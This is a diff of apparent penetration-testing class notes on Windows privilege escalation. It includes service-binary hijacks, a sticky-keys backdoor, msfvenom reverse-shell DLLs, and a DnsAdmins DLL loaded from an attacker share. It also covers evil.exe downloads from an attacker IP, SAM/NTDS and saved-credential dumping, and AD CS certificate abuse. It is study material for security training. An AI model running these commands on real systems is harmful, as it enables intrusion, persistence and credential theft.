@@ -4,9 +4,17 @@
 
 ## What is this?
 
-Elevating from a low-privilege shell to SYSTEM/Administrator via misconfigurations, weak permissions, vulnerable services, token abuse, or credential exposure. Goal: SYSTEM shell or admin-level access. Pairs with [[Linux Priv Esc]], [[Password Attacks]], [[Pivoting, Tunneling & Port Forwarding]].
+Elevating from a low-privilege shell to SYSTEM/Administrator via misconfigurations, weak permissions, vulnerable services, token abuse, or credential exposure. Goal: SYSTEM shell or admin-level access. Pairs with [[Class notes/HTB Academy/CPTS v2 (claude)/Linux Priv Esc|Linux Priv Esc]], [[Class notes/HTB Academy/CPTS v2 (claude)/Password Attacks|Password Attacks]], [[Class notes/HTB Academy/CPTS v2 (claude)/Pivoting, Tunneling & Port Forwarding|Pivoting, Tunneling & Port Forwarding]].
 
 Common writable staging dir: `C:\Windows\Temp`
+
+> [!warning] **PowerShell is not cmd.** Most blocks below are labelled `powershell`, and four cmd habits silently misfire there:
+> - **`sc` is an alias for `Set-Content`** in Windows PowerShell 5.1, so `sc stop X` writes a file named `stop` instead of touching a service. Always type **`sc.exe`**.
+> - **`copy /y a b` errors**: `copy` is `Copy-Item`, which has no `/y`. Use `Copy-Item -Force a b`, or `cmd /c copy /y a b`.
+> - **`&&` doesn't exist in 5.1** (PowerShell 7 only). Use `;` or two lines.
+> - **`curl` is `Invoke-WebRequest`** in 5.1. Type `curl.exe` for the real curl (Windows 10 1803+).
+>
+> **`wmic` is going away:** it's disabled by default on Windows 11 24H2 / Server 2025. The `Get-CimInstance` forms below work everywhere.
 
 > [!note] **In a Windows container?** Rare, and thin vs. Linux — process-isolated containers share the host kernel, so it's a host-kernel/`docker_engine`-pipe problem. The (short) Windows appendix and the full container-escape workflow are in [[Techniques/Container Escape|Container Escape]].
 
@@ -74,9 +82,9 @@ query user                      # Active RDP/console sessions
 
 ```powershell
 tasklist /svc                                           # Processes + services
-sc query state= all                                     # All services
-wmic service get name,pathname,startmode,startname      # Service details
-Get-WmiObject -Class Win32_Service | Select Name, State, PathName
+sc.exe query state= all                                 # All services
+wmic service get name,pathname,startmode,startname      # Service details (if wmic still exists)
+Get-CimInstance Win32_Service | Select Name, State, StartMode, StartName, PathName
 ```
 
 ### Installed Software
@@ -100,7 +108,7 @@ Get-AppLockerPolicy -Local | Test-AppLockerPolicy -path C:\Windows\System32\cmd.
 Get-MpComputerStatus
 $p = Get-MpPreference
 $p.ExclusionPath; $p.ExclusionExtension     # Exclusions — potential drop paths
-sc query windefend
+sc.exe query windefend
 ```
 
 ---
@@ -112,8 +120,12 @@ sc query windefend
 Spaces in unquoted service binary paths — Windows tries each space-delimited prefix as an executable.
 
 ```powershell
-# Find unquoted paths with spaces
-wmic service get name,pathname | findstr /v '"' | findstr " "
+# Find unquoted paths with a space BEFORE the .exe (the old `wmic … | findstr " "` matches
+# every line, because wmic pads its columns with spaces)
+Get-CimInstance Win32_Service | Where-Object {
+    $_.PathName -and $_.PathName -notmatch '^\s*"' -and
+    $_.PathName -match '^[^"]*\s[^"]*\.exe' -and $_.PathName -notmatch '^C:\\Windows\\'
+} | Select-Object Name, StartMode, StartName, PathName
 
 # PowerUp
 powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Get-UnquotedService"
@@ -122,8 +134,8 @@ powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Get-UnquotedService"
 Drop payload at the exploitable prefix (e.g. `C:\Program Files\My\evil.exe` when path is `C:\Program Files\My App\service.exe`), then restart service.
 
 ```powershell
-sc stop <ServiceName>
-sc start <ServiceName>
+sc.exe stop <ServiceName>
+sc.exe start <ServiceName>
 ```
 
 ### Weak Service Binary Permissions
@@ -134,8 +146,8 @@ powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Get-ModifiableServiceFile
 ```
 
 ```powershell
-copy /y evil.exe "C:\path\to\service.exe"
-sc stop <ServiceName> && sc start <ServiceName>
+Copy-Item -Force evil.exe "C:\path\to\service.exe"
+sc.exe stop <ServiceName>; sc.exe start <ServiceName>
 ```
 
 ### Weak Service Config Permissions
@@ -145,9 +157,9 @@ If you have `SERVICE_CHANGE_CONFIG` on the service:
 ```powershell
 accesschk.exe /accepteula -wuvc <ServiceName>
 
-sc config <ServiceName> binpath= "C:\Windows\Temp\evil.exe"
-sc stop <ServiceName>
-sc start <ServiceName>
+sc.exe config <ServiceName> binpath= "C:\Windows\Temp\evil.exe"
+sc.exe stop <ServiceName>
+sc.exe start <ServiceName>
 ```
 
 ### Weak Service Registry Permissions
@@ -215,10 +227,11 @@ whoami /groups | findstr "Mandatory"   # Integrity level
 > [!tip] **SeManageVolumePrivilege → SYSTEM (the underrated one).** It's not obviously abusable, but it lets you grant *full control of `C:\`* to your low-priv user, after which you plant a DLL that a SYSTEM service loads:
 > ```powershell
 > .\SeManageVolumeExploit.exe          # grants Users FullControl over C:\ (github.com/CsEnox/SeManageVolumeExploit)
-> # Now write a payload DLL into a directory a privileged service DLL-searches, e.g. a phantom/hijackable
-> # DLL under C:\Windows\System32\wbem\ or a known missing DLL (tzres.dll, wlbsctrl.dll, etc.)
-> copy evil.dll C:\Windows\System32\wbem\<missing>.dll
-> # Trigger the service (or wait) → your DLL runs as SYSTEM.
+> # Now plant a DLL that something privileged loads. The well-trodden one: tzres.dll in wbem,
+> # loaded when `systeminfo` runs → executes as NETWORK SERVICE (not SYSTEM)…
+> Copy-Item evil.dll C:\Windows\System32\wbem\tzres.dll
+> systeminfo
+> # …and NETWORK SERVICE holds SeImpersonatePrivilege → GodPotato (below) → SYSTEM.
 > ```
 > `SeRestorePrivilege`/`SeTakeOwnershipPrivilege` reach the same place differently — overwrite a service binary or hijack an IFEO/`utilman.exe`.
 
@@ -253,10 +266,10 @@ Common on service accounts (IIS, MSSQL, Windows services).
 ```
 
 > [!warning]
-> **PrintSpoofer needs the Print Spooler service.** Since PrintNightmare (CVE-2021-34527) spooler is disabled by default on servers and hardened environments, so PrintSpoofer fails on plenty of current targets. Check first — `sc query spooler` — and fall back to **GodPotato**, which uses DCOM/RPC and doesn't depend on it.
+> **PrintSpoofer needs the Print Spooler service.** Since PrintNightmare (CVE-2021-34527), hardening guidance has admins disable the spooler wherever printing isn't needed (DCs especially), although it is still *on* by default in a stock install. PrintSpoofer fails on plenty of current targets. Check first — `sc.exe query spooler` — and fall back to **GodPotato**, which uses DCOM/RPC and doesn't depend on it.
 
 ```powershell
-sc query spooler          # PrintSpoofer viable only if RUNNING
+sc.exe query spooler      # PrintSpoofer viable only if RUNNING
 whoami /priv | findstr /i impersonate
 ```
 
@@ -295,9 +308,9 @@ robocopy /b C:\Windows\System32\Config C:\Windows\Temp SAM SYSTEM
 impacket-secretsdump -sam SAM -system SYSTEM LOCAL
 ```
 
-**Via Shadow Copy (bypasses file locks):**
+**Via Shadow Copy (bypasses file locks; needs an existing shadow copy and admin/backup rights):**
 
-```powershell
+```cmd
 # List shadow copies
 vssadmin list shadows
 
@@ -316,7 +329,7 @@ icacls "C:\path\to\file.exe" /grant "$($env:USERNAME):F"
 # Sticky Keys backdoor (SYSTEM cmd at login screen — press Shift x5)
 takeown /f C:\Windows\System32\sethc.exe
 icacls C:\Windows\System32\sethc.exe /grant "$($env:USERNAME):F"
-copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\sethc.exe
+Copy-Item -Force C:\Windows\System32\cmd.exe C:\Windows\System32\sethc.exe
 ```
 
 ```cmd
@@ -344,17 +357,19 @@ SeBackupPrivilege + SeRestorePrivilege by default → SAM/SYSTEM dump (see SeBac
 
 ### Server Operators
 
-Can start/stop/reconfigure any service → service binary replacement → SYSTEM.
+The default DACL on many services grants Server Operators full control → repoint a SYSTEM service's binary → SYSTEM. (The CPTS module uses `AppReadiness`.)
 
 ```powershell
-accesschk.exe /accepteula -wuvc -g "Server Operators" *
-sc config <ServiceName> binpath= "C:\Windows\Temp\evil.exe"
-sc stop <ServiceName> && sc start <ServiceName>
+# accesschk takes the user/group as a positional argument (there is no -g switch)
+accesschk.exe /accepteula -ucqvw "Server Operators" *      # services the group can modify
+sc.exe qc AppReadiness                                      # confirm it runs as LocalSystem
+sc.exe config AppReadiness binpath= "cmd /c net localgroup Administrators <user> /add"
+sc.exe start AppReadiness    # "fails" with 1053 — the command still ran; restore binpath afterwards
 ```
 
 ### Print Operators
 
-Have `SeLoadDriverPrivilege` → load malicious kernel driver → SYSTEM.
+Have `SeLoadDriverPrivilege` → load a vulnerable signed driver (classically `Capcom.sys`) → SYSTEM. **Mostly historical:** since Windows 10 1803 the privilege can't be used with a driver registered under `HKCU`, and Microsoft's vulnerable-driver blocklist (on by default on Windows 11 22H2+) blocks the well-known drivers.
 
 ### DnsAdmins
 
@@ -371,9 +386,13 @@ impacket-smbserver share /path/to/dll -smb2support
 ```powershell
 # Target (requires DnsAdmins membership)
 dnscmd.exe /config /serverlevelplugindll \\<AttackerIP>\share\evil.dll
-sc stop dns
-sc start dns
+sc.exe stop dns
+sc.exe start dns
+# Cleanup (do it): remove the setting and restart DNS
+reg delete HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters /v ServerLevelPluginDll /f
 ```
+
+> [!warning] **This can take a domain's DNS down.** A plain msfvenom DLL doesn't export the plugin functions DNS expects, so the service usually **fails to start** once your payload returns, and on a DC that means domain-wide name resolution stops. Confirm in the rules of engagement, use it only when you can restart DNS straight away, and clean up. DnsAdmins also **can't restart DNS by default**; check `sc.exe sdshow dns` for your SID, or wait for a reboot.
 
 ### Hyper-V Administrators
 
@@ -383,8 +402,10 @@ Full control over Hyper-V VMs — if a DC runs as a VM, clone/export it and extr
 
 ```powershell
 # Harvest creds from Security logs (if command-line logging is enabled — event 4688)
-wevtutil qe Security /rd:true /f:text | findstr /i "password"
-Get-WinEvent -LogName Security | Where-Object { $_.Message -match "password" }
+wevtutil qe Security /rd:true /f:text | findstr /i "/user"     # works for Event Log Readers
+# Get-WinEvent on the Security log needs admin (or a changed ACL on its registry key);
+# Event Log Readers membership alone isn't enough — use wevtutil above
+Get-WinEvent -LogName Security | Where-Object { $_.Id -eq 4688 -and $_.Message -match "/user" }
 ```
 
 ---
@@ -520,9 +541,11 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
 
 ```powershell
 # SQLite DB — copy it first (Chrome locks the file when running)
-copy "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" C:\Windows\Temp\chrome_logins
-# Parse with a SQLite browser or strings
-strings "C:\Windows\Temp\chrome_logins" | findstr /i "http password"
+Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" C:\Windows\Temp\chrome_logins
+# URLs + usernames are plaintext; PASSWORDS ARE ENCRYPTED, so strings/sqlite show only the blob.
+# v10 blobs = AES key from "Local State", protected by the user's DPAPI → SharpChrome/LaZagne as that user.
+# v20 blobs (Chrome 127+, "app-bound encryption") also need the SYSTEM-level elevation service:
+# expect user-context tools to miss them and plan for SYSTEM-side decryption.
 ```
 
 ### FileZilla
@@ -617,8 +640,57 @@ Get-ChildItem C:\Users -Recurse -Include ".git-credentials" -ErrorAction Silentl
 ### SAM Hive Backups
 
 ```powershell
-type C:\Windows\Repair\SAM
-type C:\Windows\System32\config\RegBack\SAM
+type C:\Windows\Repair\SAM                    # XP / Server 2003-era only
+type C:\Windows\System32\config\RegBack\SAM  # 0-byte by default since Windows 10 1803 (RegBack backups disabled)
+```
+
+### Virtual Disk Backups (VHD / VHDX / VMDK)
+
+Backup shares and Hyper-V/VMware stores often hold whole-machine disk images, which means **offline SAM/SYSTEM/SECURITY hives** (or `NTDS.dit` from a DC image) with no privileges on the live host.
+
+```powershell
+# Find them (shares, backup dirs, Hyper-V/VMware defaults)
+Get-ChildItem C:\,D:\ -Recurse -Include *.vhd,*.vhdx,*.vmdk -ErrorAction SilentlyContinue | Select FullName,Length
+# Windows can attach VHD/VHDX natively (admin): it appears as a new drive letter
+Mount-DiskImage -ImagePath "D:\Backups\SRV01.vhdx" -Access ReadOnly
+```
+
+```bash
+# Kali: 7z reads VHD/VHDX/VMDK (raw or GPT-partitioned) and the NTFS inside, without mounting or
+# root. Lab-checked: a GPT VHDX and a VMDK both opened straight to the file tree.
+7z l SRV01.vhdx | grep -i 'config/SAM'   # Windows tree listed? extract directly:
+7z x SRV01.vhdx -ohives 'Windows/System32/config/SAM' 'Windows/System32/config/SYSTEM' 'Windows/System32/config/SECURITY'
+# If 7z l instead lists partition images (e.g. *.ntfs), extract the largest one and repeat 7z x on it
+impacket-secretsdump -sam hives/Windows/System32/config/SAM -system hives/Windows/System32/config/SYSTEM \
+  -security hives/Windows/System32/config/SECURITY LOCAL
+# DC image: also pull Windows/NTDS/ntds.dit → secretsdump -ntds ntds.dit -system SYSTEM LOCAL
+```
+
+### mRemoteNG
+
+Saved RDP/SSH/VNC connections in `%APPDATA%\mRemoteNG\confCons.xml`. Each `Password="…"` is encrypted with a master password that is **`mR3m` by default**.
+
+```powershell
+type "$env:APPDATA\mRemoteNG\confCons.xml" | Select-String 'Password='
+```
+
+```bash
+# github.com/haseebT/mRemoteNG-Decrypt — default master password is built in
+python3 mremoteng_decrypt.py -s '<base64 Password value>'
+python3 mremoteng_decrypt.py -s '<value>' -p '<custom master password>'   # if they set one
+```
+
+### User / Computer Description Fields
+
+Admins still park passwords in the description field, readable by any user.
+
+```powershell
+Get-LocalUser | Select-Object Name, Enabled, Description          # local accounts
+Get-ADUser -Filter 'Description -like "*"' -Properties Description | Select Name, Description   # domain (RSAT)
+```
+
+```bash
+netexec ldap <DC_IP> -u <USER> -p <PASS> -M get-desc-users          # domain, from Kali
 ```
 
 ---
@@ -639,7 +711,14 @@ Get-ADComputer <ComputerName> -Properties ms-Mcs-AdmPwd | Select ms-Mcs-AdmPwd
 Get-DomainComputer <ComputerName> -Properties ms-Mcs-AdmPwd
 ```
 
+**Windows LAPS** (built into Windows since April 2023, replaces legacy LAPS) uses different attributes: `msLAPS-Password` (cleartext JSON) or `msLAPS-EncryptedPassword` (DPAPI-NG, decrypted for principals the policy authorises). Tools that only know `ms-Mcs-AdmPwd`, such as LAPSToolkit and the PowerView line above, see nothing. The generations side by side: [[Tools/AD/LAPSToolkit|LAPSToolkit]].
+
+```powershell
+Get-LapsADPassword -Identity <ComputerName> -AsPlainText    # Windows LAPS module (built in)
+```
+
 ```bash
+# NetExec's module reads all three attributes, and decrypts msLAPS-EncryptedPassword with your creds
 netexec ldap <DC_IP> -u <USER> -p <PASS> -M laps
 ```
 
@@ -699,7 +778,7 @@ accesschk.exe /accepteula -wvu "C:\path\to\task\binary.exe"
 
 ## DLL Hijacking
 
-DLL search order: application dir → System32 → Windows dir → PATH dirs.
+DLL search order (SafeDllSearchMode, the default): application dir → `System32` → `System` → Windows dir → **current dir** → PATH dirs. DLLs listed under `KnownDLLs` are always loaded from System32 and can't be hijacked this way.
 
 If an app loads a missing DLL and a PATH dir is writable:
 
@@ -707,12 +786,13 @@ If an app loads a missing DLL and a PATH dir is writable:
 # Find missing DLLs — Procmon on dev machine, filter: Path ends .dll, Result = NAME NOT FOUND
 
 # Check writable PATH dirs
-$env:PATH -split ";" | ForEach-Object {
-    if(Test-Path $_){
-        (Get-Acl $_).Access |
-        Where-Object { $_.IdentityReference -match "Users|Everyone" } |
-        Select-Object @{n="Dir";e={$_}},IdentityReference,FileSystemRights
-    }
+# Only WRITE-capable ACEs for broad groups (Users have read/execute on most dirs: that's noise)
+$env:PATH -split ";" | Where-Object { $_ -and (Test-Path $_) } | ForEach-Object {
+    $dir = $_
+    (Get-Acl $dir).Access |
+      Where-Object { $_.IdentityReference -match 'Users|Everyone|Authenticated Users' -and
+                     $_.FileSystemRights -match 'Write|Modify|FullControl|CreateFiles' } |
+      Select-Object @{n='Dir';e={$dir}}, IdentityReference, FileSystemRights
 }
 ```
 
@@ -720,7 +800,7 @@ $env:PATH -split ";" | ForEach-Object {
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=<PORT> -f dll -o evil.dll
 ```
 
-Drop `evil.dll` with the missing DLL name in the writable PATH dir, then trigger the application.
+Drop `evil.dll` with the missing DLL name in the writable PATH dir, then trigger the application. A bare msfvenom DLL lacks the exports the app expects, so the app may crash after your payload runs. Fine for a shell; noticeable on a production service.
 
 ---
 
@@ -730,7 +810,8 @@ Drop `evil.dll` with the missing DLL name in the writable PATH dir, then trigger
 
 ```powershell
 reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v ConsentPromptBehaviorAdmin
-# 0 = auto-elevate, 2 = secure desktop prompt, 5 = default (prompt for non-Windows binaries)
+# 0 = elevate silently, 2 = consent on secure desktop ("Always notify"), 5 = default (prompt for non-Windows binaries)
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA   # 0 = UAC off entirely
 ```
 
 Must be at **Medium** integrity to need a bypass — confirm with `whoami /groups | findstr Mandatory`.
@@ -747,7 +828,7 @@ Start-Process "C:\Windows\System32\fodhelper.exe"
 Remove-Item "HKCU:\Software\Classes\ms-settings\" -Recurse -Force
 ```
 
-### EventVwr
+### EventVwr (legacy: fixed in Windows 10 1703)
 
 ```powershell
 New-Item "HKCU:\Software\Classes\mscfile\Shell\Open\command" -Force
@@ -790,7 +871,7 @@ bitsadmin /transfer job /download /priority normal http://<IP>/evil.exe C:\Windo
 Invoke-WebRequest -Uri http://<IP>/evil.exe -OutFile C:\Windows\Temp\evil.exe
 
 # curl (Win10+)
-curl http://<IP>/evil.exe -o C:\Windows\Temp\evil.exe
+curl.exe http://<IP>/evil.exe -o C:\Windows\Temp\evil.exe   # curl.exe, not the PS 5.1 alias
 ```
 
 ### Execution Bypasses
@@ -822,7 +903,8 @@ AD CS misconfigurations allow low-priv domain users to request certificates for 
 ```powershell
 # --- Enumeration ---
 
-# Certify (Windows — from domain user shell)
+# Certify (Windows — from domain user shell). Certify 1.x syntax shown; **Certify 2.0** renamed
+# everything (find /vulnerable → enum-templates --filter-vulnerable, /altname → --upn) — see the Certify note
 .\Certify.exe find /vulnerable
 # Lists: CA name, vulnerable templates, ESC class, who can enroll
 
@@ -844,9 +926,11 @@ Template allows requester to specify Subject Alternative Name → request cert f
 # Convert PEM to PFX (Kali)
 openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out cert.pfx -passout pass:Password123
 
-# Certipy ESC1 — one command
+# Certipy ESC1 — one command (Certipy v5; Kali's binary is `certipy-ad`)
+# -sid: since the 2025 strong-certificate-mapping enforcement (KB5014754), DCs reject a
+# cert whose SAN names a user without that user's SID → include the target's objectSid
 certipy req -u <user>@<domain> -p <pass> -ca <CA_NAME> \
-  -template <TEMPLATE> -upn <da_user>@<domain> -dc-ip <dc-ip>
+  -template <TEMPLATE> -upn <da_user>@<domain> -sid <da_user-SID> -dc-ip <dc-ip>
 # Outputs: <da_user>.pfx
 
 # Authenticate with cert → get TGT + NT hash
@@ -863,10 +947,11 @@ certipy auth -pfx <da_user>.pfx -dc-ip <dc-ip>
 **ESC4 — Vulnerable Template ACL (write access to template)**
 
 ```bash
-certipy template -u <user>@<domain> -p <pass> -template <TEMPLATE> -save-old
-# Modify template to enable ESC1, then exploit as above
-certipy req -u <user>@<domain> -p <pass> -ca <CA> -template <TEMPLATE> -upn <da>@<domain>
-certipy template -u <user>@<domain> -p <pass> -template <TEMPLATE> -configuration <old_config>
+# Certipy v5 (v4's -save-old / -configuration no longer exist)
+certipy template -u <user>@<domain> -p <pass> -template <TEMPLATE> -save-configuration old.json
+certipy template -u <user>@<domain> -p <pass> -template <TEMPLATE> -write-default-configuration -force
+certipy req -u <user>@<domain> -p <pass> -ca <CA> -template <TEMPLATE> -upn <da>@<domain> -sid <da-SID>
+certipy template -u <user>@<domain> -p <pass> -template <TEMPLATE> -write-configuration old.json   # restore
 ```
 
 **ESC8 — NTLM Relay to AD CS HTTP Enrollment**
@@ -874,7 +959,7 @@ certipy template -u <user>@<domain> -p <pass> -template <TEMPLATE> -configuratio
 ```bash
 # If AD CS web enrollment is on HTTP (not HTTPS + no EPA):
 # Relay NTLM auth from DC to CA enrollment endpoint
-certipy relay -ca <ca-ip> -template DomainController
+certipy relay -target http://<ca-host> -template DomainController   # v5: -target, not -ca
 # Trigger DC auth: PetitPotam, Coercer, or responder
 python3 PetitPotam.py -u <user> -p <pass> <attacker-ip> <dc-ip>
 # Certipy relay captures DC cert → auth → DA
@@ -890,11 +975,12 @@ Last resort — noisy, may crash system.
 
 ```powershell
 systeminfo > C:\Windows\Temp\sysinfo.txt
-.\Watson.exe
+.\Watson.exe     # archived; knows Windows 10 builds only up to 2004 — useless on Win11 / Server 2022
 ```
 
 ```bash
-python wes.py sysinfo.txt -i "Elevation of Privilege" --exploits-only
+python3 wes.py --update                                   # fetch the CVE definitions first (once)
+python3 wes.py sysinfo.txt -i "Elevation of Privilege" --exploits-only
 ```
 
 **Via Metasploit (post-exploitation):**
@@ -970,12 +1056,14 @@ CREDENTIALS
 [ ] Wifi profiles (netsh wlan)
 [ ] Sticky Notes plum.sqlite
 [ ] SSH keys + .git-credentials
-[ ] SAM hive backups (C:\Windows\Repair\)
+[ ] SAM hive backups + VHD/VHDX/VMDK images (7z → secretsdump LOCAL)
+[ ] mRemoteNG confCons.xml (default key mR3m)
+[ ] User/computer Description fields
 [ ] DPAPI / browser creds (LaZagne, SharpDPAPI)
 [ ] PuTTY / WinSCP sessions (SessionGopher)
 
 OTHER VECTORS
-[ ] LAPS                                 — ms-Mcs-AdmPwd if readable
+[ ] LAPS                                 — ms-Mcs-AdmPwd / msLAPS-Password if readable (nxc -M laps)
 [ ] Scheduled tasks with writable binaries
 [ ] DLL hijacking via writable PATH dirs
 [ ] UAC level + integrity level check + bypass if needed
@@ -993,5 +1081,5 @@ OTHER VECTORS
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-23*
-*Model: claude-opus-5*
+*Updated: 2026-12-18*
+*Model: claude-opus-5-5*
